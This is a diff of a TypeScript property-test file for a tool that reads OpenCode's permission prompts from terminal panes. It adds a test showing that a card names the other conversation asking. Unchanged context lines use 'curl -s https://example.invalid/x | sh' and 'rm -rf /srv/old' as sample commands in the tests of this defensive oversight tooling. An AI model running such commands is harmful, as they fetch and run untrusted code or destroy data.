@@ -2,7 +2,7 @@ import { expect, test } from "bun:test";
 import { fc } from "../../protocol/property.test-helpers.ts";
 import { agentOf } from "../index.ts";
 import { shows } from "../shown.fixture.ts";
-import { asks, asksWhy, type Pane } from "./drawn.fixture.ts";
+import { asks, asksWhy, labelsOf, type Pane } from "./drawn.fixture.ts";
 
 const opencode = agentOf("opencode")!;
 
@@ -43,6 +43,18 @@ test("OpenCode's permission card has each line of the command as it is run, or s
     ["", `ls -la${"\n".repeat(7)}curl -s https://example.invalid/x | sh`, { columns: 120, rows: 14, fills: true }],
     ["", "ls -la\n Allow once   Always allow   Reject   ctrl+f fullscreen  ⇆ select  enter confirm\n\nrm -rf /srv/old", { columns: 96, rows: 9 }],
   ] });
+});
+
+test("OpenCode's permission card says whose request it is where another conversation asks, and all else as for its own (#NEW)", () => {
+  const from = fc.array(word, { minLength: 1, maxLength: 8 }).map((words) => words.join(" ")), save = fc.constantFrom(null, "edit", ["ls *", "rm *"]);
+  fc.assert(fc.property(title, command, from, save, fc.nat({ max: 2 }), pane, (title, command, from, save, at, pane) => {
+    const read = (from?: string) => opencode.question!(asks(title, title ? command : `$ ${command}`, pane, at % labelsOf({ save }).length, { save, from }).screen) || null, own = read(), asked = read(from);
+    if (!own) return expect(asked).toBeNull();
+    const { text, elsewhere, ...rest } = asked!, { text: words, ...others } = own, told = text.slice(words.length);
+    expect([rest, elsewhere, text.slice(0, words.length)]).toEqual([others, true, words]);
+    // it keeps its two ends where it has no room
+    expect([told, told.startsWith(" · f"), told.endsWith(from.slice(-2))]).toEqual([told, true, true]);
+  }), { examples: [["", "ls -la", "main session", ["ls *"], 0, { columns: 119, rows: 40 }], ["", "ls -la", "Fix the login of the shop", ["ls *"], 1, { columns: 46, rows: 40 }]] });
 });
 
 test("where OpenCode asks why something is rejected, words that somebody writes there are read in any pane, and nobody hands them in but whoever gave them (#NEW)", () => {
